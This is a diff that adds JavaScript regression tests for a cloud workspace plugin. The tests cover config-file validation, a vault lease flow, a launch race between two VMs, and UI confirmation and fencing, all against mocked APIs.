+      assert.equal(scanSym.profiles.length, 0, 'P2-1: Symlinked config.env MUST be rejected via O_NOFOLLOW');
+
+      const bigDir = path.join(tmpP21, 'big');
+      fs.mkdirSync(bigDir, { recursive: true });
+      fs.writeFileSync(path.join(bigDir, 'config.env'), `CLOUDDIVE_BACKEND=cnb\nCLOUDDIVE_REPO=acme/big\n# ${'A'.repeat(70000)}\n`);
+      const scanBig = workerMod.scanCloudDiveHome(bigDir);
+      assert.equal(scanBig.profiles.length, 0, 'P2-1: Oversized (>64KB) config.env MUST be rejected');
+    } finally {
+      fs.rmSync(tmpP21, { recursive: true, force: true });
+    }
+  }
+});
+
+test('v0.6.0 Group 10 (P1-5 Real Integrated Regressions): real Worker prepare_isolated_new end-to-end lease flow, real dual-VM delayed-empty-list launch race (<=1 POST), real UI VM evaluation (panel/workspace/settings no pre-selection + real settings UI confirm_pending_secrets_sync + delete-recreate race refusal), and GitHub autoAttachedLossless 2nd cold start', async () => {
+  const fullSecretsReady = [
+    { key: 'cnb_token', saved: true }, { key: 'cnb_git_token', saved: true },
+    { key: 'github_token', saved: true }, { key: 'github_sync_pat', saved: true },
+    { key: 'clouddive_api_token', saved: true }, { key: 'gateway_sync_token', saved: true }, { key: 'archive_key', saved: true },
+  ];
+
+  // 1. P1-5a: Real Worker prepare_isolated_new + real Vault lease/journal end-to-end auto-create flow (NO hand-crafted fake lease!)
+  {
+    const tmpHome = fs.mkdtempSync(path.join(os.tmpdir(), 'clouddive-p15-real-'));
+    const srvUser = http.createServer((req, res) => {
+      if (req.url === '/user') {
+        res.writeHead(200, { 'Content-Type': 'application/json' });
+        res.end(JSON.stringify({ username: 'u-e2e' }));
+        return;
+      }
+      res.writeHead(404);
+      res.end('{}');
+    });
+    await new Promise((r) => srvUser.listen(0, '127.0.0.1', r));
+    const apiEp = `http://127.0.0.1:${srvUser.address().port}`;
+    try {
+      let createdSlug = '';
+      const tmplSha = 'f'.repeat(40);
+      const hReal = createBrainHarness({
+        kvInitial: { default_backend: 'cnb', profiles: [] },
+        secretsInitial: fullSecretsReady,
+        nodeHandler: async (req) => {
+          if (req.method === 'cnb/sync_secrets' && req.params?.action === 'prepare_isolated_new') {
+            try {
+              const r = await workerMod.handleRpcMethod(
+                'cnb/sync_secrets',
+                { ...req.params, _testPluginHome: tmpHome, _testApiEndpoint: apiEp },
+                { secrets: { cnb_git_token: 'cnb-e2e-real-tok' } },
+              );
+              return { ok: true, result: r };
+            } catch (err) {
+              return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+            }
+          }
+          if (req.method.startsWith('vault/') && req.method !== 'vault/proxy_fetch') {
+            try {
+              const r = await workerMod.handleRpcMethod(req.method, { ...(req.params || {}), pluginHome: tmpHome }, {}, { fromStdio: false });
+              return { ok: true, result: r };
+            } catch (err) {
+              return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+            }
+          }
+          if (req.method === 'cnb/bootstrap_repo') {
+            return {
+              ok: true,
+              result: {
+                ok: true,
+                skippedExisting: false,
+                written: ['.cnb.yml', '.cnb/web_trigger.yml', '.cnb/api_trigger.yml', '.gitignore'],
+                gitignoreStatus: 'created',
+                commitOid: 'e'.repeat(40),
+                templateSha: tmplSha,
+              },
+            };
+          }
+          if (req.method === 'cnb/sync_secrets') {
+            return cnbSyncSecretsOk(req.params);
+          }
+          if (req.method === 'vault/proxy_fetch') {
+            const u = String(req.params.url || '');
+            const m = String(req.params.method || 'GET').toUpperCase();
+            if (u === 'https://api.cnb.cool/acme/-/repos' && m === 'POST') {
+              const b = JSON.parse(req.params.body || '{}');
+              if (b.name === 'secrets') return { ok: true, result: { ok: true, status: 201, body: JSON.stringify({ id: 'sec-e2e', path: 'acme/secrets', visibility_level: 'Private' }) } };
+              createdSlug = `acme/${b.name}`;
+              return { ok: true, result: { ok: true, status: 201, body: JSON.stringify({ id: 'desk-e2e', path: createdSlug, visibility_level: 'Private', default_branch: 'main' }) } };
+            }
+            if (createdSlug && u === `https://api.cnb.cool/${createdSlug}` && m === 'GET') {
+              return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ id: 'desk-e2e', path: createdSlug, visibility_level: 'Private', default_branch: 'main' }) } };
+            }
+            if (createdSlug && u === `https://api.cnb.cool/${createdSlug}/-/git/contents/.cnb.yml?ref=main`) {
+              return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ sha: tmplSha, content: Buffer.from('ok').toString('base64') }) } };
+            }
+            if (u.startsWith('https://api.cnb.cool/workspace/list')) {
+              return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-e2e-1', slug: createdSlug, branch: 'main', status: 'running', business_id: 'biz-e2e' }], total: 1, has_more: false }) } };
+            }
+            if (u.endsWith('/health')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) } };
+            if (u.endsWith('/status')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-e2e-1', repo: createdSlug, ready: true, cpus: 4 }) } };
+            if (u.endsWith('/viewer-ticket')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ viewerPath: '/viewer?ticket=tk-e2e' }) } };
+            return { ok: true, result: { ok: true, status: 404, body: '{}' } };
+          }
+          return { ok: true, result: { ok: true } };
+        },
+        fetchHandler: async (req) => {
+          const u = String(req.url || '');
+          if (u === 'https://api.cnb.cool/user') return { ok: true, status: 200, body: JSON.stringify({ username: 'u-e2e' }) };
+          if (u.startsWith('https://api.cnb.cool/user/groups')) return { ok: true, status: 200, body: JSON.stringify([{ full_path: 'acme' }]) };
+          if (u.startsWith('https://api.cnb.cool/user/repos') || u.includes('/acme/-/repos')) return { ok: true, status: 200, body: '[]' };
+          return { ok: true, status: 404, body: '{}' };
+        },
+      });
+      const rE2e = await hReal.callTool('clouddive_up', { backend: 'cnb', openViewer: false });
+      assert.equal(rE2e.resMsg.ok, true, `Real Worker prepare_isolated_new e2e failed: ${JSON.stringify(rE2e.resMsg)}`);
+      const committedProf = hReal.getKv().profiles[0];
+      assert.equal(committedProf.vaultMode, 'isolated');
+      const scopeStatus = await vaultMod.inspectInitScope({ pluginHome: tmpHome, scope: committedProf.vaultScope });
+      assert.equal(scopeStatus.initState, 'ready', 'P1-5: Real Worker Vault scope MUST transition cleanly to ready via real lease flow');
+      assert.equal(hReal.secretPutCalls.length, 0);
+    } finally {
+      srvUser.close();
+      fs.rmSync(tmpHome, { recursive: true, force: true });
+    }
+  }
+
+  // 2. P1-5b + P0-7: Real dual-VM delayed-empty-list launch race!
+  //    VM-B's initial workspace/list stalls and returns [] AFTER VM-A acquires _launchPending, POSTs workspace/start, and releases!
+  //    Inside-lock re-list in VM-B MUST see VM-A's running workspace -> strictly 1 total POST /workspace/start!
+  {
+    let sharedKv = {
+      default_backend: 'cnb',
+      defaultProfileId: 'p-race-launch',
+      profiles: [{ id: 'p-race-launch', label: 'Race', backend: 'cnb', repo: 'acme/race-launch', branch: 'main', port: 18866, secretBindingVerified: true }],
+    };
+    let startPostCount = 0;
+    let instanceRunning = false;
+    let vmBFirstListPausedResolve;
+    const vmBFirstListPaused = new Promise((r) => { vmBFirstListPausedResolve = r; });
+    let releaseVmBFirstList;
+    const vmBFirstListGate = new Promise((r) => { releaseVmBFirstList = r; });
+
+    const makeLaunchVm = (isVmB) => {
+      let listCallCount = 0;
+      return createBrainHarness({
+        kvInitial: sharedKv,
+        kvFetchOverride: async (init) => {
+          if (init.method === 'PUT') {
+            sharedKv = JSON.parse(init.body);
+            return { ok: true, status: 204, json: async () => ({}) };
+          }
+          return { ok: true, status: 200, json: async () => structuredClone(sharedKv) };
+        },
+        fetchHandler: async (req) => {
+          const u = String(req.url || '');
+          const m = String(req.method || 'GET').toUpperCase();
+          if (u === 'https://api.cnb.cool/acme/race-launch') {
+            return { ok: true, status: 200, body: JSON.stringify({ id: 'rl-1', visibility_level: 'Private' }) };
+          }
+          if (u.startsWith('https://api.cnb.cool/workspace/list')) {
+            listCallCount += 1;
+            if (isVmB && listCallCount === 1) {
+              // VM-B's FIRST pre-lock list pauses and later returns stale empty []!
+              vmBFirstListPausedResolve();
+              await vmBFirstListGate;
+              return { ok: true, status: 200, body: JSON.stringify({ list: [], total: 0, has_more: false }) };
+            }
+            return {
+              ok: true,
+              status: 200,
+              body: JSON.stringify({
+                list: instanceRunning ? [{ sn: 'sn-rl-1', slug: 'acme/race-launch', branch: 'main', status: 'running', business_id: 'biz-rl' }] : [],
+                total: instanceRunning ? 1 : 0,
+                has_more: false,
+              }),
+            };
+          }
+          if (u === 'https://api.cnb.cool/acme/race-launch/-/workspace/start' && m === 'POST') {
+            startPostCount += 1;
+            instanceRunning = true;
+            return { ok: true, status: 201, body: JSON.stringify({ sn: 'sn-rl-1' }) };
+          }
+          if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
+          if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-rl-1', repo: 'acme/race-launch', ready: true, cpus: 4 }) };
+          if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ viewerPath: '/viewer?ticket=tk-rl' }) };
+          return { ok: true, status: 404, body: '{}' };
+        },
+      });
+    };
+
+    const vmA = makeLaunchVm(false);
+    const vmB = makeLaunchVm(true);
+    const pB = vmB.callTool('clouddive_up', { profile: 'p-race-launch', openViewer: false });
+    await vmBFirstListPaused;
+    // While VM-B is stalled in pre-lock empty list, VM-A creates the workspace and releases _launchPending!
+    const resA = await vmA.callTool('clouddive_up', { profile: 'p-race-launch', openViewer: false });
+    assert.equal(resA.resMsg.ok, true);
+    assert.equal(startPostCount, 1);
+    assert.equal(Object.keys(sharedKv._launchPending || {}).length, 0);
+    // Now release VM-B's stale empty list -> VM-B acquires _launchPending, re-lists inside lock, sees sn-rl-1, and reuses with 0 extra POSTs!
+    releaseVmBFirstList();
+    const resB = await pB;
+    assert.equal(resB.resMsg.ok, true);
+    assert.equal(startPostCount, 1, 'P0-7/P1-5: Delayed empty list in VM-B MUST NOT trigger a 2nd workspace/start POST');
+    assert.equal(resB.resMsg.result.sn, 'sn-rl-1');
+  }
+
+  // 3. P1-5c + P0-3 + P0-8: Real VM evaluation of ui/settings.js, ui/panel.js, ui/workspace.js!
+  //    (a) Multi-repo / 1-trusted+unprobed / multi-org discovery NEVER pre-selects repos[0] or prefills owners[0]
+  //    (b) Real settings.js UI renders pendingSecretsSync unlock card, requires 3 checkboxes, invokes ui/confirm_pending_secrets_sync with exact fence fields,
+  //        AND delete-recreate race during verification is rejected with STALE_OPERATION_FENCED!
+  {
+    const createMinimalUiDom = (initialIds = []) => {
+      const elements = new Map();
+      const makeEl = (tag = 'div', id = '') => {
+        const listeners = new Map();
+        const children = [];
+        const el = {
+          tagName: String(tag).toUpperCase(),
+          id,
+          value: '',
+          textContent: '',
+          hidden: false,
+          disabled: false,
+          checked: false,
+          open: false,
+          className: '',
+          style: {},
+          dataset: {},
+          children,
+          classList: {
+            add() {},
+            remove() {},
+            toggle() {},
+            contains() { return false; },
+          },
+          setAttribute(k, v) { this[k] = v; },
+          getAttribute(k) { return this[k] ?? null; },
+          removeAttribute(k) { delete this[k]; },
+          focus() {},
+          appendChild(child) {
+            children.push(child);
+            if (child?.id) elements.set(child.id, child);
+            return child;
+          },
+          addEventListener(type, fn) {
+            if (!listeners.has(type)) listeners.set(type, []);
+            listeners.get(type).push(fn);
+          },
+          async dispatch(type, ev = {}) {
+            const list = listeners.get(type) || [];
+            for (const fn of list) {
+              await fn({ target: el, currentTarget: el, preventDefault() {}, ...ev });
+            }
+          },
+          querySelectorAll(sel) {
+            const out = [];
+            const walk = (node) => {
+              for (const ch of node.children || []) {
+                if (sel === 'input[type="checkbox"]' && ch.tagName === 'INPUT' && ch.type === 'checkbox') out.push(ch);
+                if (sel === 'button' && ch.tagName === 'BUTTON') out.push(ch);
+                walk(ch);
+              }
+            };
+            walk(el);
+            return out;
+          },
+        };
+        if (id) elements.set(id, el);
+        return el;
+      };
+      for (const id of initialIds) makeEl('div', id);
+      const doc = {
+        documentElement: { lang: 'zh-CN' },
+        body: makeEl('body', '__body'),
+        activeElement: null,
+        getElementById(id) {
+          return elements.get(id) || null;
+        },
+        querySelectorAll() { return []; },
+        createElement(tag) { return makeEl(tag); },
+        addEventListener() {},
+      };
+      return { doc, elements, makeEl };
+    };
+
+    const runSettingsUiHarness = async ({ kvData, secretsData, rpcResponder }) => {
+      const ids = [
+        'init-backend', 'init-owner', 'init-repo-name', 'init-profile-id', 'init-vault-isolated', 'init-vault-mode',
+        'init-vault-scope', 'init-vault-token', 'init-output', 'btn-discover-repos', 'btn-set-quick-start',
+        'set-discover-wrap', 'set-discover-status', 'set-attach-count', 'set-attach-repo-list', 'set-attach-form',
+        'set-attach-slug', 'set-attach-profile-id', 'set-attach-adopt-wrap', 'set-attach-adoption-mode',
+        'set-attach-user-tok-wrap', 'set-attach-hint', 'btn-set-attach-submit', 'set-cnb-zero-org-banner',
+        'profile-list', 'profile-banner', 'pending-ops-box', 'btn-use-cnb', 'btn-use-github',
+        'init-form', 'btn-init-submit', 'advanced-gateway-secrets-details',
+      ];
+      const { doc, elements } = createMinimalUiDom(ids);
+      elements.get('init-backend').value = 'cnb';
+      const rpcLog = [];
+      const secretPuts = [];
+      const win = {
+        location: { search: '?locale=zh-CN' },
+        addEventListener() {},
+      };
+      class MockBc {
+        constructor() { this.onmessage = null; }
+        postMessage(msg) {
+          if (msg?.type === 'rpc-call') {
+            rpcLog.push(msg);
+            Promise.resolve(rpcResponder(msg.method, msg.params)).then((reply) => {
+              this.onmessage?.({ data: { ...(reply || {}), type: 'rpc-reply', reqId: msg.reqId } });
+            });
+          }
+        }
+      }
+      const sandbox = {
+        window: win,
+        document: doc,
+        URL,
+        URLSearchParams,
+        BroadcastChannel: MockBc,
+        crypto: globalThis.crypto,
+        setTimeout,
+        clearTimeout,
+        setInterval,
+        clearInterval,
+        btoa: (s) => Buffer.from(String(s), 'binary').toString('base64'),
+        atob: (s) => Buffer.from(String(s), 'base64').toString('binary'),
+        fetch: async (url, init = {}) => {
+          const u = String(url || '');
+          const m = String(init.method || 'GET').toUpperCase();
+          if (u === '/kv') return { ok: true, status: 200, json: async () => structuredClone(kvData) };
+          if (u === '/secrets' && m === 'GET') return { ok: true, status: 200, json: async () => structuredClone(secretsData) };
+          if (u.startsWith('/secrets/') && m === 'PUT') { secretPuts.push(u); return { ok: true, status: 204, json: async () => ({}) }; }
+          return { ok: true, status: 200, json: async () => ({}) };
+        },
+      };
+      vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/shared.js'), 'utf8'), sandbox, { filename: 'ui/shared.js' });
+      vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/settings.js'), 'utf8'), sandbox, { filename: 'ui/settings.js' });
+      await new Promise((r) => setTimeout(r, 40));
+      return { elements, rpcLog, secretPuts };
+    };
+
+    const runPanelUiHarness = async ({ kvData, secretsData, rpcResponder }) => {
+      const ids = [
+        'tab-workbench', 'tab-create', 'tab-prefs', 'pane-workbench', 'pane-create', 'pane-prefs',
+        'init-backend', 'init-owner', 'init-owner-select', 'init-owner-manual-wrap', 'init-repo-name', 'init-profile-id',
+        'init-vault-isolated', 'init-vault-mode', 'init-vault-scope', 'init-vault-token', 'init-form', 'btn-init-submit',
+        'panel-attach-form', 'attach-repo-list', 'attach-selected-slug', 'attach-profile-id', 'attach-adoption-mode',
+        'attach-adoption-hint', 'attach-user-token-wrap', 'btn-attach-submit', 'btn-refresh-repos', 'btn-hero-primary',
+        'panel-notice', 'panel-notice-text', 'discover-status-bar', 'mode-attach-count', 'profile-strip',
+      ];
+      const { doc, elements } = createMinimalUiDom(ids);
+      elements.get('init-backend').value = 'cnb';
+      const rpcLog = [];
+      const secretPuts = [];
+      const win = { location: { search: '?locale=zh-CN' }, addEventListener() {} };
+      class MockBc {
+        constructor() { this.onmessage = null; }
+        postMessage(msg) {
+          if (msg?.type === 'rpc-call') {
+            rpcLog.push(msg);
+            Promise.resolve(rpcResponder(msg.method, msg.params)).then((reply) => {
+              this.onmessage?.({ data: { ...(reply || {}), type: 'rpc-reply', reqId: msg.reqId } });
+            });
+          }
+        }
+      }
+      const sandbox = {
+        window: win, document: doc, URL, URLSearchParams, BroadcastChannel: MockBc, crypto: globalThis.crypto,
+        setTimeout, clearTimeout, setInterval, clearInterval,
+        btoa: (s) => Buffer.from(String(s), 'binary').toString('base64'),
+        atob: (s) => Buffer.from(String(s), 'base64').toString('binary'),
+        fetch: async (url, init = {}) => {
+          const u = String(url || '');
+          const m = String(init.method || 'GET').toUpperCase();
+          if (u === '/kv') return { ok: true, status: 200, json: async () => structuredClone(kvData) };
+          if (u === '/secrets' && m === 'GET') return { ok: true, status: 200, json: async () => structuredClone(secretsData) };
+          if (u.startsWith('/secrets/') && m === 'PUT') { secretPuts.push(u); return { ok: true, status: 204, json: async () => ({}) }; }
+          return { ok: true, status: 200, json: async () => ({}) };
+        },
+      };
+      vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/shared.js'), 'utf8'), sandbox, { filename: 'ui/shared.js' });
+      vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/panel.js'), 'utf8'), sandbox, { filename: 'ui/panel.js' });
+      await new Promise((r) => setTimeout(r, 40));
+      return { elements, rpcLog, secretPuts };
+    };
+
+    const runWorkspaceUiHarness = async ({ kvData, secretsData, rpcResponder }) => {
+      const ids = [
+        'profiles-grid', 'ws-init-panel', 'ws-init-owner', 'ws-init-owner-select', 'ws-init-owner-manual-wrap',
+        'ws-init-repo-name', 'ws-init-profile-id', 'ws-init-vault-isolated', 'ws-init-vault-mode',
+        'ws-init-vault-scope', 'ws-init-vault-token', 'ws-init-form', 'ws-init-submit', 'ws-attach-form',
+        'ws-attach-repo-list', 'ws-attach-selected-slug', 'ws-attach-profile-id', 'ws-attach-adoption-mode',
+        'ws-attach-submit', 'ws-btn-refresh-repos', 'ws-btn-quick-start', 'ws-banner', 'ws-banner-text',
+      ];
+      const { doc, elements } = createMinimalUiDom(ids);
+      const rpcLog = [];
+      const secretPuts = [];
+      const win = { location: { search: '?locale=zh-CN' }, addEventListener() {} };
+      class MockBc {
+        constructor() { this.onmessage = null; }
+        postMessage(msg) {
+          if (msg?.type === 'rpc-call') {
+            rpcLog.push(msg);
+            Promise.resolve(rpcResponder(msg.method, msg.params)).then((reply) => {
+              this.onmessage?.({ data: { ...(reply || {}), type: 'rpc-reply', reqId: msg.reqId } });
+            });
+          }
+        }
+      }
+      const sandbox = {
+        window: win, document: doc, URL, URLSearchParams, BroadcastChannel: MockBc, crypto: globalThis.crypto,
+        setTimeout, clearTimeout, setInterval, clearInterval,
+        btoa: (s) => Buffer.from(String(s), 'binary').toString('base64'),
+        atob: (s) => Buffer.from(String(s), 'base64').toString('binary'),
+        fetch: async (url, init = {}) => {
+          const u = String(url || '');
+          const m = String(init.method || 'GET').toUpperCase();
+          if (u === '/kv') return { ok: true, status: 200, json: async () => structuredClone(kvData) };
+          if (u === '/secrets' && m === 'GET') return { ok: true, status: 200, json: async () => structuredClone(secretsData) };
+          if (u.startsWith('/secrets/') && m === 'PUT') { secretPuts.push(u); return { ok: true, status: 204, json: async () => ({}) }; }
+          return { ok: true, status: 200, json: async () => ({}) };
+        },
+      };
+      vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/shared.js'), 'utf8'), sandbox, { filename: 'ui/shared.js' });
+      vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/workspace.js'), 'utf8'), sandbox, { filename: 'ui/workspace.js' });
+      await new Promise((r) => setTimeout(r, 40));
+      return { elements, rpcLog, secretPuts };
+    };
+
+    // (a) Multi-repo + multi-org + 1-trusted+unprobed in ALL 3 UIs (settings.js, panel.js, workspace.js) -> NEVER prefills owners[0] or pre-selects repos[0]!
+    for (const discPayload of [
+      {
+        enumerationComplete: true, ownersComplete: true, owners: ['org-a', 'org-b'], suggestedOwner: '',
+        repos: [
+          { slug: 'org-a/d1', owner: 'org-a', isCloudDive: true, probeState: 'confirmed_clouddive', trustedAutoAttach: true },
+          { slug: 'org-b/d2', owner: 'org-b', isCloudDive: true, probeState: 'confirmed_clouddive', trustedAutoAttach: true },
+        ],
+        trustedCloudDive: [{ slug: 'org-a/d1' }, { slug: 'org-b/d2' }],
+        suspectCloudDive: [], unprobedCount: 0, probeFailedCount: 0, unknownVisibilityCount: 0,
+      },
+      {
+        enumerationComplete: true, ownersComplete: true, owners: ['org-a'], suggestedOwner: 'org-a',
+        repos: [{ slug: 'org-a/d1', owner: 'org-a', isCloudDive: true, probeState: 'confirmed_clouddive', trustedAutoAttach: true }],
+        trustedCloudDive: [{ slug: 'org-a/d1' }],
+        suspectCloudDive: [], unprobedCount: 1, probeFailedCount: 0, unknownVisibilityCount: 0,
+      },
+    ]) {
+      const commonRpc = async (m) => {
+        if (m === 'ui/discover_account_repos') return { ok: true, result: discPayload };
+        if (m === 'ui/list_statuses') return { ok: true, result: { profiles: [], defaultProfileId: '', defaultBackend: 'cnb' } };
+        if (m === 'ui/plugin_home_status') return { ok: true, result: { initialized: true, vaultHealthy: true, scopes: [] } };
+        if (m === 'ui/get_ai_config') return { ok: true, result: { ok: true } };
+        return { ok: true, result: {} };
+      };
+      // 1) settings.js
+      const ui = await runSettingsUiHarness({ kvData: { default_backend: 'cnb', profiles: [] }, secretsData: fullSecretsReady, rpcResponder: commonRpc });
+      await ui.elements.get('btn-discover-repos').dispatch('click');
+      await new Promise((r) => setTimeout(r, 40));
+      assert.equal(ui.elements.get('set-attach-form').hidden, true, 'P0-3/P1-5: settings.js MUST NOT pre-select repos[0] on multi-repo or unprobed discovery');
+      assert.equal(ui.elements.get('btn-set-quick-start').hidden, true, 'P0-3/P1-5: settings.js MUST NOT enable 1-click quick start on ambiguous discovery');
+      if (discPayload.owners.length > 1) {
+        assert.equal(ui.elements.get('init-owner').value, '', 'P0-3/P1-5: settings.js MUST NOT prefill owners[0] when multiple orgs exist');
+      }
+      // 2) panel.js
+      const pUi = await runPanelUiHarness({ kvData: { default_backend: 'cnb', profiles: [] }, secretsData: fullSecretsReady, rpcResponder: commonRpc });
+      await new Promise((r) => setTimeout(r, 40));
+      assert.equal(pUi.elements.get('panel-attach-form').hidden, true, 'P0-3/P1-5: panel.js MUST NOT pre-select repos[0] on multi-repo or unprobed discovery');
+      await pUi.elements.get('btn-hero-primary').dispatch('click');
+      await new Promise((r) => setTimeout(r, 30));
+      assert.equal(pUi.rpcLog.some((c) => c.method === 'ui/up'), false, 'P0-3/P1-5: clicking panel.js hero primary on ambiguous discovery MUST NOT trigger ui/up');
+      if (discPayload.owners.length > 1) {
+        assert.equal(pUi.elements.get('init-owner').value, '', 'P0-3/P1-5: panel.js MUST NOT prefill owners[0] when multiple orgs exist');
+      }
+      // 3) workspace.js
+      const wUi = await runWorkspaceUiHarness({ kvData: { default_backend: 'cnb', profiles: [] }, secretsData: fullSecretsReady, rpcResponder: commonRpc });
+      await new Promise((r) => setTimeout(r, 40));
+      assert.equal(wUi.elements.get('ws-attach-form').hidden, true, 'P0-3/P1-5: workspace.js MUST NOT pre-select repos[0] on multi-repo or unprobed discovery');
+      assert.equal(wUi.elements.get('ws-btn-quick-start').hidden, true, 'P0-3/P1-5: workspace.js MUST hide 1-click quick start on ambiguous discovery');
+      if (discPayload.owners.length > 1) {
+        assert.equal(wUi.elements.get('ws-init-owner').value, '', 'P0-3/P1-5: workspace.js MUST NOT prefill owners[0] when multiple orgs exist');
+      }
+    }
+
+    // (b) P0-7 UI check: submitting init-form in settings.js with missing global secrets performs 0 PUT /secrets!
+    {
+      const uiNoSec = await runSettingsUiHarness({
+        kvData: { default_backend: 'cnb', profiles: [] },
+        secretsData: [{ key: 'cnb_token', saved: true }, { key: 'cnb_git_token', saved: true }, { key: 'clouddive_api_token', saved: false }, { key: 'archive_key', saved: false }],
+        rpcResponder: async () => ({ ok: true, result: {} }),
+      });
+      uiNoSec.elements.get('init-owner').value = 'acme';
+      uiNoSec.elements.get('init-repo-name').value = 'desk-new';
+      uiNoSec.elements.get('init-profile-id').value = 'p-new';
+      await uiNoSec.elements.get('init-form').dispatch('submit');
+      assert.equal(uiNoSec.secretPuts.length, 0, 'P0-7: settings.js init-form submit MUST perform 0 premature PUT /secrets');
+    }
+
+    // (c) P0-8 + P1-5: Real settings.js UI pendingSecretsSync unlock card + real Brain delete-recreate race refusal!
+    {
+      let ghProfileReplacedDuringCheck = false;
+      const pendingProfile = {
+        id: 'gh-pend-ui',
+        label: 'GH Pending UI',
+        backend: 'github',
+        repo: 'octo/gh-pend-ui',
+        branch: 'main',
+        port: 18866,
+        repoStableId: '880011',
+        vaultMode: 'inherit',
+        vaultScope: 'default',
+        secretBindingVerified: false,
+        pendingSecretsSync: {
+          required: true,
+          pendingOpId: 'pend-op-exact-1',
+          pendingGeneration: 1,
+          repoStableId: '880011',
+          credentialSource: 'global-vault',
+          vaultScope: 'default',
+          secretsUrl: 'https://github.com/octo/gh-pend-ui/settings/secrets/codespaces',
+          items: { apiToken: 'pending', archiveKey: 'pending' },
+        },
+      };
+      const hBrain = createBrainHarness({
+        kvInitial: { default_backend: 'github', defaultProfileId: 'gh-pend-ui', profiles: [pendingProfile] },
+        secretsInitial: fullSecretsReady,
+        fetchHandler: async (req) => {
+          const u = String(req.url || '');
+          if (u === 'https://api.github.com/repos/octo/gh-pend-ui') {
+            return { ok: true, status: 200, body: JSON.stringify({ id: 880011, full_name: 'octo/gh-pend-ui', private: true, default_branch: 'main' }) };
+          }
+          if (u === 'https://api.github.com/repos/octo/gh-pend-ui/codespaces/secrets') {
+            if (ghProfileReplacedDuringCheck) {
+              // Simulate concurrent delete + recreate of same profileId WITHOUT repoStableId / with NEW pendingOpId mid-verify!
+              const kvRef = hBrain.getKv();
+              kvRef.profiles = [{
+                ...pendingProfile,
+                repoStableId: '',
+                pendingSecretsSync: { ...pendingProfile.pendingSecretsSync, pendingOpId: 'pend-op-NEW-2', pendingGeneration: 2, repoStableId: '' },
+              }];
+            }
+            return { ok: true, status: 200, body: JSON.stringify({ secrets: [{ name: 'CLOUDDIVE_API_TOKEN' }, { name: 'CLOUDDIVE_ARCHIVE_KEY' }] }) };
+          }
+          return { ok: true, status: 404, body: '{}' };
+        },
+      });
+      const rpcBrain = (method, params) =>
+        new Promise((resolve) => {
+          const ch = new hBrain.FakeBroadcastChannel('clouddive-plugin-v1');
+          const reqId = `ui-p08-${Date.now()}-${Math.random().toString(36).slice(2, 6)}`;
+          ch.onmessage = (ev) => {
+            if (ev.data?.type === 'rpc-reply' && ev.data.reqId === reqId) resolve(ev.data);
+          };
+          ch.postMessage({ type: 'rpc-call', reqId, method, params });
+        });
+
+      const uiUnlock = await runSettingsUiHarness({
+        kvData: hBrain.getKv(),
+        secretsData: fullSecretsReady,
+        rpcResponder: async (method, params) => {
+          if (method === 'ui/confirm_pending_secrets_sync') return rpcBrain(method, params);
+          return { ok: true, result: {} };
+        },
+      });
+      const profileListEl = uiUnlock.elements.get('profile-list');
+      const checkboxes = profileListEl.querySelectorAll('input[type="checkbox"]').filter((c) => c.dataset?.pendingCheck);
+      const unlockBtns = profileListEl.querySelectorAll('button').filter((b) => b.dataset?.pendingUnlockBtn === 'gh-pend-ui');
+      assert.equal(checkboxes.length, 3, 'P0-8: Settings UI MUST render all 3 explicit confirmation checkboxes');
+      assert.equal(unlockBtns.length, 1, 'P0-8: Settings UI MUST render the interactive pending unlock button');
+      assert.equal(unlockBtns[0].disabled, true, 'P0-8: Unlock button MUST stay disabled until all 3 checkboxes are checked');
+
+      for (const cb of checkboxes) {
+        cb.checked = true;
+        await cb.dispatch('change');
+      }
+      assert.equal(unlockBtns[0].disabled, false, 'P0-8: Unlock button enables after checking all 3 confirmations');
+
+      // First click under concurrent delete-recreate race -> MUST be fenced with STALE_OPERATION_FENCED!
+      ghProfileReplacedDuringCheck = true;
+      await unlockBtns[0].dispatch('click');
+      await new Promise((r) => setTimeout(r, 30));
+      const confirmCall = uiUnlock.rpcLog.find((c) => c.method === 'ui/confirm_pending_secrets_sync');
+      assert.ok(confirmCall, 'P0-8/P1-5: Settings UI MUST invoke ui/confirm_pending_secrets_sync');
+      assert.equal(confirmCall.params.expectedPendingOpId, 'pend-op-exact-1');
+      assert.equal(confirmCall.params.expectedPendingGeneration, 1);
+      assert.equal(confirmCall.params.expectedRepo, 'octo/gh-pend-ui');
+      assert.equal(confirmCall.params.expectedRepoStableId, '880011');
+      assert.equal(confirmCall.params.expectedCredentialSource, 'global-vault');
+      assert.equal(confirmCall.params.expectedVaultScope, 'default');
+      assert.match(uiUnlock.elements.get('profile-banner').textContent, /并发变更|删建替换|STALE_OPERATION_FENCED|fenced/i, 'P0-8: Delete-recreate race MUST refuse unlock with STALE_OPERATION_FENCED');
+      assert.equal(hBrain.getKv().profiles[0].pendingSecretsSync?.required, true, 'P0-8: Pending lock MUST stay intact after fenced race');
+
+      // Now restore original profile and click again without race -> unlocks atomically!
+      hBrain.getKv().profiles = [structuredClone(pendingProfile)];
+      ghProfileReplacedDuringCheck = false;
+      await unlockBtns[0].dispatch('click');
+      await new Promise((r) => setTimeout(r, 30));
+      assert.equal(hBrain.getKv().profiles[0].pendingSecretsSync, undefined, 'P0-8: Clean UI confirm MUST atomically clear pendingSecretsSync');
+      assert.equal(hBrain.getKv().profiles[0].secretBindingVerified, true);
+    }
+  }
+
